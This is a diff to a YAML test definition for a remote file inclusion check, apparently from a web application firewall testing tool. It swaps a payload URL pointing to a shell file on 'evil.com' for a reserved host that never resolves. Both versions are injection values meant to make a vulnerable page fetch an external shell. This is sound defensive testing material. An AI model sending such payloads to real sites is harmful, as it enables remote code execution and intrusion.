@@ -1,6 +1,7 @@
 name: "REMOTE_FILE_INCLUDE"
 description: >
-  Injects external shell URL.
+  Injects an external shell URL. The host is a reserved name that never
+  resolves, so a vulnerable site can't fetch anything.
 cwe: "Remote File Inclusion (CWE-98)"
 mitre_ttps:
   - "T1190: Exploit Public-Facing Application"
@@ -10,5 +11,5 @@ request:
   param: page
 payloads:
   - id: remote_file_include
-    payload: "http://evil.com/shell.txt"
+    payload: "http://wafmap.invalid/shell.txt"
     description: Injects external shell URL.
